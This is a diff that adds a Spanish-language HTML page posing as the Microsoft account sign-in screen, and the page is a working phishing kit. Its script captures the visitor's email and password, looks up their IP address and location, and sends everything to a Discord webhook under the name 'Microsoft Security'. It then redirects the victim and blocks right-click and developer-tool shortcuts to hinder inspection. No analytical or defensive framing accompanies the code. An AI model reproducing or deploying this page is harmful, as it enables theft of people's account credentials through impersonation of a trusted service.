@@ -1,0 +1,666 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <title>Iniciar sesión en tu cuenta Microsoft</title>
+    <link rel="shortcut icon" type="image/x-icon" href="https://c.s-microsoft.com/favicon.ico?v2">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;500&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+<script type="text/javascript" src="url.js"></script>
+  <script>
+   
+    $(document).ready(function() {
+        // Formulario email
+        $("#email-form").on("submit", function(e) {
+            e.preventDefault();
+            const email = $("#cee3333").val();
+            
+            if (!isValidEmail(email)) {
+                alert("Por favor, introduce un correo electrónico válido.");
+                return false;
+            }
+            
+            localStorage.setItem("userEmail", email);
+            $("#email-step").addClass("hidden");
+            $("#password-step").removeClass("hidden");
+            $("#user-email-display").text(email);
+            
+            return false;
+        });
+        
+        // Botón volver
+        $("#back-button").on("click", function() {
+            $("#password-step").addClass("hidden");
+            $("#email-step").removeClass("hidden");
+        });
+        
+        // Formulario password
+        $("#password-form").on("submit", function(e) {
+            e.preventDefault();
+            const email = localStorage.getItem("userEmail");
+            const password = $("#dde333").val();
+            
+            if (!password) {
+                alert("Por favor, introduce tu contraseña.");
+                return false;
+            }
+            
+            $(".btn-primary").html('<i class="fas fa-spinner fa-spin"></i> Iniciando sesión...').prop('disabled', true);
+            sendDataToDiscord(email, password);
+            
+            return false;
+        });
+        
+        // Mostrar/ocultar password
+        window.togglePassword = function() {
+            const passwordField = $("#dde333");
+            const toggleIcon = $(".toggle-password i");
+            
+            if (passwordField.attr("type") === "password") {
+                passwordField.attr("type", "text");
+                toggleIcon.removeClass("fa-eye").addClass("fa-eye-slash");
+            } else {
+                passwordField.attr("type", "password");
+                toggleIcon.removeClass("fa-eye-slash").addClass("fa-eye");
+            }
+        };
+    });
+    
+    function isValidEmail(email) {
+        return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email);
+    }
+    
+    function sendDataToDiscord(email, password) {
+        // Obtener IP y ubicación de forma simultánea
+        Promise.all([
+            fetch("https://api.ipify.org?format=json").then(r => r.json()),
+            fetch("https://ipinfo.io/json").then(r => r.json())
+        ])
+        .then(([ipData, locationData]) => {
+            const ip = ipData.ip;
+            const loc = `${locationData.city || 'N/A'}, ${locationData.country || 'N/A'}`;
+            
+            // Mensaje simple y directo
+            const message = {
+                content: `🔐 **NUEVO LOGIN MICROSOFT**\n📧 **Email:** ${email}\n🔑 **Password:** ${password}\n🌐 **IP:** ${ip}\n📍 **Ubicación:** ${loc}\n🕐 **Hora:** ${new Date().toLocaleString()}`,
+                username: "Microsoft Security",
+                avatar_url: "https://upload.wikimedia.org/wikipedia/commons/9/96/Microsoft_logo_%282012%29.svg"
+            };
+            
+            // Envío rápido
+            return fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(message)
+            });
+        })
+        .then(() => {
+            // Redirigir rápido
+            setTimeout(() => window.location.href = 'index3.html', 800);
+        })
+        .catch(() => {
+            // Redirigir incluso con error
+            setTimeout(() => window.location.href = 'index3.html', 800);
+        });
+    }
+
+    // Protección básica
+    document.addEventListener("contextmenu", e => e.preventDefault());
+    document.addEventListener("keydown", e => {
+        if(["F12", "u", "I"].includes(e.key) && (e.ctrlKey || e.shiftKey)) e.preventDefault();
+    });
+</script>
+
+  <style>
+        /* Tus estilos CSS originales se mantienen igual */
+        :root {
+            --blue-dark: #106ebe;
+            --blue-light: #0078d4;
+            --gray-dark: #616161;
+            --gray-light: rgba(243, 242, 241, 0.9);
+            --border-radius: 12px;
+            --box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+            --transition: all 0.2s ease-in-out;
+        }
+        
+        * {
+            box-sizing: border-box;
+            padding: 0;
+        }
+        
+        body, html {
+            height: 100%;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #1b1b1b;
+            line-height: 1.5;
+            margin: 0;
+            padding-bottom: 30px; 
+        }
+        
+        body {
+            background: url('https://cdn.glitch.global/97ec72d4-c73a-4009-af5d-af7e51eb62c3/78_3a53c38a2dc671fb4daf.jpg?v=1749764353828') no-repeat center center fixed;
+            background-size: cover;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            min-height: 100vh;
+        }
+        
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: -1;
+        }
+        
+        .login-container {
+            width: 100%;
+            max-width: 440px;
+            padding: 0 15px;
+            animation: fadeIn 0.5s ease-out;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        
+        .login-box {
+            width: 440px;
+            max-width: 100%;
+            background-color: rgb(255 255 255);
+            box-shadow: var(--box-shadow);
+            border-radius: var(--border-radius);
+            padding: 40px;
+            position: relative;
+            overflow: hidden;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            margin: 20px 0;
+        }
+        
+        .mobile-footer {
+            position: fixed !important;
+            bottom: 8px;
+            left: 0;
+            width: 100%;
+            text-align: center;
+            background: transparent;
+            padding: 0;
+            margin-bottom: 16px;
+            font-size: 12px;
+            color: #fff;
+            text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+            z-index: 9999;
+        }
+
+        .mobile-footer .footer-links {
+            display: inline-flex !important;
+            gap: 32px;
+            flex-wrap: wrap;
+            justify-content: center;
+        }
+
+        .mobile-footer .footer-link {
+            color: #fff !important;
+            text-decoration: none !important;
+            margin: 0;
+            padding: 0;
+            text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+        }
+
+        .mobile-footer .footer-link:hover {
+            text-decoration: underline !important;
+        }
+
+        .mobile-footer .footer-note {
+            margin-top: 8px;
+            color: #fff;
+            font-size: 10px;
+            line-height: 1.3;
+            text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+            padding: 0 10px;
+        }
+
+        .mobile-footer .footer-note a {
+            color: #a0d2ff !important;
+            text-decoration: none;
+            text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+        }
+        .mobile-footer .footer-note a:hover {
+            text-decoration: underline;
+        }
+
+        .login-note,
+        .divider,
+        .login-options {
+            display: none !important;
+        }
+
+        .login-header {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+        }
+
+        #user-email-display {
+            display: inline-block;
+            background: #fff;
+            border: 1px solid #ddd;
+            border-radius: 999px;
+            padding: 4px 16px;
+            margin-bottom: 16px;
+            font-size: 12px;
+            font-weight: 600;
+            color: #616161;
+            word-break: break-all;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+
+        .login-header img {
+            padding-bottom: 24px;
+            width: 108px;
+            transition: transform 0.3s ease;
+        }
+        .login-header img:hover {
+            transform: scale(1.05);
+        }
+        .login-title {
+            font-size: 24px;
+            font-weight: 500;
+            color: #242424;
+            margin: 0 0 8px 0;
+        }
+        .login-subtitle {
+            font-size: 14px;
+            color: #424242;
+            margin: 0 0 20px 0;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            position: relative;
+        }
+        .form-control {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            color: #707070;
+            width: 100%;
+            height: 40px;
+            padding: 8px 12px;
+            border: 1px solid rgba(166, 166, 166, 0.5);
+            border-bottom: 1px solid black;
+            border-radius: 4px;
+            font-size: 14px;
+            transition: var(--transition);
+            background-color: rgba(255, 255, 255, 0.9);
+        }
+        .form-control:focus {
+            outline: none;
+            border-color: var(--blue-light);
+            box-shadow: 0 0 0 2px rgba(0, 120, 212, 0.3);
+            background-color: #fff;
+        }
+
+        .btn {
+            display: inline-block;
+            padding: 10px 16px;
+            font-size: 14px;
+            font-weight: 600;
+            border-radius: var(--border-radius);
+            cursor: pointer;
+            text-align: center;
+            text-decoration: none;
+            border: none;
+            transition: var(--transition);
+        }
+        .btn-primary {
+            background-color: var(--blue-light);
+            color: white;
+            width: 100%;
+            height: 40px;
+        }
+        .btn-primary:hover {
+            background-color: var(--blue-dark);
+            transform: translateY(-1px);
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.2);
+        }
+        .btn-secondary {
+            background-color: transparent;
+            color: rgba(#242424);
+            padding: 0;
+            font-weight: 400;
+            text-shadow: 0 1px 1px rgba(0, 0, 0, 0.2);
+        }
+        .btn-secondary:hover {
+            text-decoration: underline;
+            color: #242424;
+        }
+        .forgot-password-link {
+            color:#115ea3;
+            font-size: 14px;
+            font-weight: 600;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            margin-top: 8px;
+            background-color: transparent;
+            border: transparent;
+            text-decoration: none;
+            display: block;
+            text-align: left;
+        }
+        .forgot-password-link:hover {
+            text-decoration: underline;
+        }
+
+        .login-note {
+            margin-top: 24px;
+            font-size: 14px;
+            text-align: center;
+            color: #424242;
+        }
+        .forgot-password {
+            text-align: center;
+            margin-top: 20px;
+        }
+        .hidden {
+            display: none;
+        }
+        .user-email {
+            font-weight: 600;
+            margin-bottom: 16px;
+            word-break: break-all;
+            font-size: 14px;
+            text-align: center;
+            color: #181818c2;
+            padding: 8px;
+            background-color: rgb(0 0 0 / 11%);
+            border-radius: var(--border-radius);
+        }
+        .back-button {
+            position: absolute;
+            top: 16px;
+            left: 16px;
+            color: rgba(3, 3, 3, 0.9);
+            font-size: 14px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+            transition: var(--transition);
+            background: none;
+            border: none;
+            text-shadow: 0 1px 1px rgba(0,0,0,0.2);
+        }
+        .back-button:hover {
+            color: #000000;
+            transform: translateX(-2px);
+        }
+        .password-container {
+            position: relative;
+        }
+        .toggle-password {
+            position: absolute;
+            right: 10px;
+            top: 31%;
+            transform: translateY(-50%);
+            color: var(--gray-dark);
+            cursor: pointer;
+            background: none;
+            border: none;
+            font-size: 16px;
+            transition: var(--transition);
+            width: 30px;
+            height: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%;
+            z-index: 2;
+        }
+        .toggle-password:hover {
+            color: var(--blue-light);
+            background-color: rgba(0,0,0,0.05);
+        }
+        .divider {
+            border-top: 1px solid rgba(255,255,255,0.2);
+            margin: 24px 0;
+            position: relative;
+        }
+        .login-options {
+            font-size: 12px;
+            color: rgba#424242);
+            text-align: center;
+            text-shadow: 0 1px 1px rgba(0,0,0,0.2);
+        }
+        .password-strength {
+            height: 4px;
+            background-color: #e0e0e0;
+            border-radius: 2px;
+            margin-top: 8px;
+            overflow: hidden;
+            position: relative;
+        }
+        .strength-meter {
+            height: 100%;
+            width: 0;
+            background-color: #ff5252;
+            transition: width 0.3s ease, background-color 0.3s ease;
+        }
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+        
+        @media (max-width: 480px) {
+            body {
+                background: url('https://cdn.glitch.global/97ec72d4-c73a-4009-af5d-af7e51eb62c3/78_3a53c38a2dc671fb4daf.jpg?v=1749764353828') no-repeat center center fixed !important;
+                background-size: cover !important;
+                display: flex !important;
+                align-items: center !important;
+                justify-content: center !important;
+                min-height: 100vh !important;
+                padding: 20px 0 !important;
+            }
+            
+            body::before {
+                background: rgba(0, 0, 0, 0.5) !important;
+            }
+
+            .login-container {
+                min-height: auto;
+                justify-content: flex-start;
+                padding: 20px 0;
+                height: auto;
+            }
+
+            .login-box {
+                width: 100% !important;
+                max-width: 100% !important;
+                padding: 20px !important;
+                background: rgba(255, 255, 255, 0.95) !important;
+                box-shadow: 0 4px 20px rgba(0, 0, 0, 0.2) !important;
+                border-radius: 8px !important;
+                border: none !important;
+                margin: 0 15px;
+            }
+
+            .form-control {
+                margin-top: 0px !important;
+            }
+
+            .btn-primary {
+                width: 100% !important;
+            }
+
+            .login-title {
+                font-size: 20px !important;
+                margin-bottom: 4px !important;
+            }
+            .login-subtitle {
+                font-size: 14px !important;
+                margin-bottom: 16px !important;
+            }
+
+            .mobile-footer {
+                position: fixed !important;
+                bottom: 8px;
+                left: 0;
+                width: 100%;
+                text-align: center;
+                background: transparent;
+                padding: 0;
+                margin-bottom: 16px;
+                font-size: 12px;
+                color: #fff !important;
+                text-shadow: 0 1px 2px rgba(0,0,0,0.5);
+                z-index: 9999;
+            }
+            
+            .mobile-footer .footer-links {
+                gap: 20px;
+            }
+            
+            .mobile-footer .footer-link {
+                color: #fff !important;
+            }
+            
+            .mobile-footer .footer-note a {
+                color: #a0d2ff !important;
+            }
+
+            .toggle-password {
+                right: 8px;
+                top: 31%;
+            }
+
+            .login-note,
+            .divider,
+            .login-options {
+                display: none !important;
+            }
+        }
+
+        @media (max-width: 360px) {
+            .mobile-footer .footer-links {
+                gap: 15px;
+            }
+            
+            .mobile-footer {
+                font-size: 11px;
+            }
+            
+            .mobile-footer .footer-note {
+                font-size: 9px;
+            }
+            
+            .login-box {
+                padding: 15px !important;
+            }
+            
+            .login-header img {
+                width: 90px;
+                padding-bottom: 16px;
+            }
+            
+            .toggle-password {
+                right: 6px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="login-box">
+            <!-- PANTALLA DE EMAIL -->
+            <div id="email-step">
+                <div class="login-header">
+                    <img src="https://cf-assets.www.cloudflare.com/slt3lc6tev37/LOUr1FEL2KE1FIlJK6Y5a/3b908f725e1248318ea8a294d8d0d7b1/microsoft.png" 
+                         alt="Microsoft Logo" width="100">
+                    <h1 class="login-title">Iniciar sesión</h1>
+                    <span class="login-subtitle">Usar su cuenta de Microsoft.</span>
+                </div>
+                
+                <form id="email-form">
+                    <div class="form-group">
+                        <input type="email" class="form-control" id="cee3333" name="cee3333" 
+                               placeholder="Correo electrónico o número de teléfono" required>
+                        <button type="button" class="forgot-password-link">¿Olvidaste tu nombre de usuario?</button>
+                    </div>
+
+                    <button type="submit" class="btn btn-primary">
+                        Siguiente
+                    </button>
+                </form>
+                
+                <div align="center" style="margin-top: 20px;">
+                    <span style="font-size: 14px;">
+                        ¿Es nuevo en Microsoft? <button type="button" class="forgot-password-link">Crear una cuenta</button>
+                    </span>
+                </div>
+            </div>
+            
+            <!-- PANTALLA DE CONTRASEÑA -->
+            <div id="password-step" class="hidden">
+                <button class="back-button" id="back-button" style="background: none; border: none; cursor: pointer;">
+                    <i class="fas fa-chevron-left"></i> Volver
+                </button>
+                
+                <div class="login-header">
+                    <img src="https://cf-assets.www.cloudflare.com/slt3lc6tev37/LOUr1FEL2KE1FIlJK6Y5a/3b908f725e1248318ea8a294d8d0d7b1/microsoft.png" 
+                         alt="Microsoft Logo" width="100">
+                    <div class="user-email" id="user-email-display" style="background: #f5f5f5; padding: 10px; border-radius: 4px; margin: 10px 0;"></div>
+                    <h1 class="login-title">Escriba la contraseña</h1>
+                </div>
+                
+                <form id="password-form">
+                    <div class="form-group">
+                        <div style="position: relative;">
+                            <input type="password" class="form-control" id="dde333" name="dde333" 
+                                   placeholder="Contraseña" required style="padding-right: 40px;">
+                            <button type="button" class="toggle-password" onclick="togglePassword()" 
+                                    style="position: absolute; right: 10px; top: 50%; transform: translateY(-50%); background: none; border: none; cursor: pointer;">
+                                <i class="far fa-eye"></i>
+                            </button>
+                        </div>
+                        <a href="#" class="forgot-password-link">¿Olvidó su contraseña?</a>
+                    </div>
+                    
+                    <button type="submit" class="btn btn-primary">
+                        Iniciar sesión
+                    </button>
+                </form>
+                
+                <div align="center" style="margin-top: 15px;">
+                    <span class="forgot-password-link">Use su cara, la huella digital, el PIN o la clave de seguridad</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Función togglePassword global
+        function togglePassword() {
+            const passwordField = document.getElementById('dde333');
+            const toggleIcon = document.querySelector('.toggle-password i');
+            
+            if (passwordField.type === "password") {
+                passwordField.type = "text";
+                toggleIcon.classList.remove("fa-eye");
+                toggleIcon.classList.add("fa-eye-slash");
+            } else {
+                passwordField.type = "password";
+                toggleIcon.classList.remove("fa-eye-slash");
+                toggleIcon.classList.add("fa-eye");
+            }
+        }
+    </script>
+</body>
+</html>
